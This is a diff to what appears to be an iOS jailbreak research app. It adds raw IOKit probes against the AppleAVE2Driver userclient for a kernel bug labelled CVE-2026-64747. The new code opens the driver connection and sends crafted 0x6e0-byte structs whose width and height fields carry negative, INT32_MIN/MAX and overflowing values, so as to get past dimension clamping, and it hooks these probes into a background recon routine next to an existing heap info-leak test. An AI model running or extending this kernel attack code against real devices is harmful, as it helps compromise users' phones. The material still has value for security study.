@@ -2,6 +2,7 @@
 // Self-contained copy of the ave_recon fuzz from OurSword.m; no libjailbreak.
 #import <UIKit/UIKit.h>
 #import <Foundation/Foundation.h>
+#import <IOKit/IOKitLib.h>
 #include <unistd.h>
 #include <mach/mach.h>
 #include <mach/mach_host.h>
@@ -831,6 +832,104 @@ static void ipv6_recon(void)
     close(rx);
 }
 
+// ===== CVE-2026-64747: raw AppleAVE2Driver userclient probes =====
+// Direct IOConnectCallStructMethod sel1 (IO_Open), 0x6e0-byte struct.
+// Bypasses VT dimension clamping: width/height are raw int32 at +0x698/+0x69c.
+// 18.7.10 fix adds w>=0 && h>=0 && pixelProduct<=INT32_MAX + 64-bit size calc.
+#define AVE_OPEN_IN_SIZE   0x6e0
+#define AVE_OPEN_OUT_SIZE  0x28
+
+static io_connect_t ave_open_uc(void)
+{
+    io_service_t svc = MACH_PORT_NULL;
+    io_iterator_t iter = MACH_PORT_NULL;
+    CFMutableDictionaryRef match = IOServiceMatching("AppleAVE2Driver");
+    kern_return_t kr = IOServiceGetMatchingServices(MACH_PORT_NULL, match, &iter);
+    if (kr == KERN_SUCCESS && iter != MACH_PORT_NULL) {
+        svc = IOIteratorNext(iter);
+        IOObjectRelease(iter);
+    }
+    if (svc == MACH_PORT_NULL) {
+        match = IOServiceMatching("IOService");
+        kr = IOServiceGetMatchingServices(MACH_PORT_NULL, match, &iter);
+        if (kr == KERN_SUCCESS && iter != MACH_PORT_NULL) {
+            io_service_t s;
+            while ((s = IOIteratorNext(iter)) != MACH_PORT_NULL) {
+                io_name_t cls; IOObjectGetClass(s, cls);
+                if (strstr(cls, "AVE")) { svc = s; break; }
+                IOObjectRelease(s);
+            }
+            IOObjectRelease(iter);
+        }
+    }
+    if (svc == MACH_PORT_NULL) { printf("[i] ave-raw: no AppleAVE2 service\n"); return MACH_PORT_NULL; }
+    io_connect_t conn = MACH_PORT_NULL;
+    for (uint32_t type = 0; type <= 7; type++) {
+        kr = IOServiceOpen(svc, mach_task_self(), type, &conn);
+        printf("[i] ave-raw: open type=%u kr=0x%x conn=%u\n", type, kr, conn);
+        if (kr == KERN_SUCCESS && conn != MACH_PORT_NULL) break;
+    }
+    IOObjectRelease(svc);
+    return conn;
+}
+
+static void ave_open_preset(io_connect_t conn, const char *name,
+                            int32_t w, int32_t h, int variant)
+{
+    uint8_t *in = calloc(1, AVE_OPEN_IN_SIZE);
+    uint8_t *out = calloc(1, AVE_OPEN_OUT_SIZE);
+    if (!in || !out) { free(in); free(out); return; }
+    memcpy(in + 0x28, "803.73.1", 9);   // kext version string check
+    if (variant == 1) {
+        *(uint64_t *)(in + 0x00) = 0x1000;
+        *(uint64_t *)(in + 0x08) = 0x1000;
+        *(uint64_t *)(in + 0x10) = 0;
+    } else if (variant == 2) {
+        *(uint64_t *)(in + 0x00) = 0x4000;
+        *(uint64_t *)(in + 0x08) = 0x4000;
+        *(uint64_t *)(in + 0x10) = 0x1000;
+        in[0x38] = 1;
+    }
+    *(int32_t *)(in + 0x698) = w;
+    *(int32_t *)(in + 0x69c) = h;
+    size_t outSize = AVE_OPEN_OUT_SIZE;
+    printf("[i] ave-raw: open %s v%d %dx%d ...\n", name, variant, w, h);
+    kern_return_t kr = IOConnectCallStructMethod(conn, 1, in,
+                                               AVE_OPEN_IN_SIZE, out, &outSize);
+    printf("[i] ave-raw: %s v%d -> kr=0x%x outSize=0x%zx out0=%016llx\n",
+           name, variant, kr, outSize, *(uint64_t *)out);
+    free(in); free(out);
+}
+
+static void ave_raw_probes(void)
+{
+    io_connect_t conn = ave_open_uc();
+    if (conn == MACH_PORT_NULL) return;
+    struct { const char *n; int32_t w, h; } cases[] = {
+        {"control",   1920, 1080},
+        {"neg-1x-1",  -1, -1},
+        {"neg-1x1080",-1, 1080},
+        {"neg-1080x-1",1080, -1},
+        {"min-x2",    INT32_MIN, 2},
+        {"max-x2",    INT32_MAX, 2},
+        {"a46341",    46341, 46341},
+        {"a65535",    65535, 65535},
+        {"w1Gx2",     0x40000000, 2},
+        {"w46340x46340", 46340, 46340},
+        {"w65535x32768", 65535, 32768},
+        {"w32768x65535", 32768, 65535},
+    };
+    for (unsigned i = 0; i < sizeof(cases)/sizeof(cases[0]); i++) {
+        ave_open_preset(conn, cases[i].n, cases[i].w, cases[i].h, 0);
+        usleep(100000);
+    }
+    ave_open_preset(conn, "pos-v1", 1920, 1080, 1);
+    ave_open_preset(conn, "neg-v1", -1, -1, 1);
+    ave_open_preset(conn, "neg-v2", -1, -1, 2);
+    IOServiceClose(conn);
+    printf("[i] ave-raw: probes done\n");
+}
+
 // ===== CVE-2026-43654: CMSG padding heap info leak =====
 // sbcreatecontrol never zeroes CMSG_SPACE-CMSG_LEN padding; stale mbuf heap
 // bytes leak into recvmsg control buffer. Local UDP loopback, unprivileged.
@@ -942,6 +1041,7 @@ static void cmsg_leak_test(void)
     printf("[i] AVETest: ipv6 28972 sweep starting\n");
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
+        ave_raw_probes();
         ipv6_recon();
         printf("[i] AVETest: ipv6 sweep finished\n");
     });
